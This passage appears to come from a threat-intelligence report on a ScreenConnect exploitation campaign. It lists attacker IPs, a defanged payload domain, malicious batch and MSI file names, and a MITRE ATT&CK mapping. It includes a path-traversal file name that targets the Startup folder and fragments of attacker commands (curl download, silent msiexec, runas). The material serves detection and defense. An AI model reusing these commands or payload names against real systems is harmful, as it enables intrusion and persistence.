-%TEMP%\wupdate_<8hex>.msi
-
-Downloaded stage-2 MSI
-
-update_224ac089.bat
-
-Guest-pushed first stage that led to the full compromise
-
-xhsdf_wrwerhjf_shhdga
-
-Argument passed to the first-stage batch file
-
-update.bat, update_<8hex>.bat
-
-Names of files sprayed by attacker guests
-
-marker.txt
-
-Canary file pushed to test exploitation
-
-../../../AppData/Roaming/Microsoft/Windows/STARTM~1/Programs/Startup/Sync.bat
-
-Path-traversal file name pushed by attacker guests
-
-Run-Lateral.bat, svc_payload.cmd
-
-Other guest-pushed file names
-
-194.15.36[.]33
-
-IP that masterdarky[.]com resolves to
-
-162.35.40[.]249
-
-Sprayer IP
-
-64.20.44[.]120
-
-Sprayer IP
-
-103.195.102[.]66
-
-Sprayer IP
-
-103.195.102[.]76
-
-Sprayer IP
-
-199.127.60[.]150
-
-Sprayer IP
-
-199.127.62[.]58
-
-Sprayer IP
-
-181.215.242[.]106
-
-Sprayer IP
-
-162.35.167[.]105
-
-Sprayer IP
-
-23.92.65[.]131
-
-Sprayer IP
-
-23.94.77[.]110
-
-Sprayer IP
-
-198.23.165[.]181
-
-Sprayer IP
-
-107.173.186[.]58
-
-Sprayer IP
-
-50.114.203[.]14
-
-Sprayer IP
-
-38.18.228[.]165
-
-Sprayer IP
-
-66.118.239[.]23
-
-Sprayer IP
-
-74.235.98[.]176
-
-Sprayer IP
-
-172.81.61[.]149
-
-Sprayer IP
-
-178.173.246[.]85
-
-Sprayer IP
-
-154.30.4[.]248
-
-Sprayer IP
-
-107.148.223[.]103
-
-Sprayer IP
-
-103.195.100[.]70
-
-Sprayer IP
-
-103.195.100[.]69
-
-Sprayer IP
-
-38.18.229[.]249
-
-Sprayer IP
-
-98.142.247[.]243
-
-Sprayer IP
-
-45.13.233[.]32
-
-Sprayer IP
-
-38.18.228[.]173
-
-Sprayer IP
-
-199.127.60[.]149
-
-Sprayer IP
-
-91.224.92[.]167
-
-Pushed marker.txt canary (hand-operated guest)
-
-91.224.92[.]83
-
-Pushed Run-Lateral.bat
-
-193.26.115[.]63
-
-Pushed Startup Sync.bat traversal
-
-57.128.131[.]66
-
-Pushed Startup Sync.bat traversal
-
-107.148.223[.]37
-
-Pushed svc_payload.cmd
-
-MITRE ATT&CK Mapping
-
-Tactic
-
-Technique
-
-Context
-
-Resource Development
-
-Acquire Infrastructure: Domains (T1583.001)
-
-Attacker-run masterdarky[.]com served the payload and hosted the rogue ScreenConnect relay
-
-Resource Development
-
-Stage Capabilities: Upload Malware (T1608.001)
-
-WindowsUpdate.msi hosted at hxxps://masterdarky[.]com/WindowsUpdate.msi
-
-Initial Access
-
-Trusted Relationship (T1199)
-
-Attackers joined real MSP customer support sessions as extra guests, and sprayed MSP ScreenConnect servers to reach technician workstations
-
-Execution
-
-Exploitation for Client Execution (T1203)
-
-Exploited CVE-2026-84869 so the technician's ScreenConnect host client ran guest-pushed files (update_224ac089.bat, marker.txt) without a prompt
-
-Execution
-
-Command and Scripting Interpreter: Windows Command Shell (T1059.003)
-
-Guest-pushed .bat/.cmd files (update_<8hex>.bat, Sync.bat, Run-Lateral.bat, svc_payload.cmd)
-
-Execution
-
-Command and Scripting Interpreter: PowerShell (T1059.001)
-
-Batch script relaunched itself through PowerShell; Start-Process launched the payload
-
-Persistence
-
-Boot or Logon Autostart Execution: Registry Run Keys / Startup Folder (T1547.001)
-
-Path traversal (../../../AppData/Roaming/.../Startup/Sync.bat) to drop a script into the technician's Startup folder
-
-Persistence / Privilege Escalation
-
-Create or Modify System Process: Windows Service (T1543.003)
-
-sc config seclogon start= auto and net start seclogon
-
-Privilege Escalation / Defense Evasion
-
-Access Token Manipulation: Create Process with Token (T1134.002)
-
-runas /trustlevel:0x20000 launched the payload under a different trust level
-
-Stealth
-
-Hide Artifacts: Hidden Window (T1564.003)
-
-Script relaunched itself hidden through PowerShell and WScript.Shell
-
-Stealth
-
-Deobfuscate/Decode Files or Information (T1140)
-
-Decoded a Base64 Telegram bot token and chat ID
-
-Stealth
-
-System Binary Proxy Execution: Msiexec (T1218.007)
-
-msiexec /a ... TARGETDIR=%LOCALAPPDATA%\wclient_224ac089 /qn unpacked the MSI as an administrative image, leaving no install record
-
-Stealth
-
-Obfuscated Files or Information: Compile After Delivery (T1027.004)
-
-csc.exe compiled code from a PowerShell Add-Type call
-
-Stealth
-
-Masquerading: Match Legitimate Name or Location (T1036.005)
-
-Rogue client named WindowsUpdate.WindowsClient.exe; installer saved as wupdate_<id>.msi
-
-Discovery
-
-Query Registry (T1012)
-
-reg query for the Windows product name and build
-
-Discovery
-
-System Information Discovery (T1082)
-
-Collected OS product name and build
-
-Discovery
-
-Software Discovery (T1518)
-
-Checked whether its own rogue client was already installed
-
-Discovery
-
-System Network Connections Discovery (T1049)
-
-net session, used to check for admin rights
-
-Command and Control
-
-Web Service: One-Way Communication (T1102.003)
-
-Reported each new victim to the operator through a Telegram bot
-
-Command and Control
-
-Ingress Tool Transfer (T1105)
-
-curl downloaded the MSI to %TEMP%\wupdate_224ac089.msi; guest pushed files over the ScreenConnect session
-
-Command and Control
-
-Application Layer Protocol: Web Protocols (T1071.001)
-
-HTTPS download with curl -A ""Mozilla/5.0"" --ssl-no-revoke --tlsv1.2 ...
-
-Command and Control
-
-Remote Access Tools: Remote Desktop Software (T1219.002)
-
-Rebranded ScreenConnect client connected to the attacker's relay (h=masterdarky[.]com&p=8041)",first-party,8,full
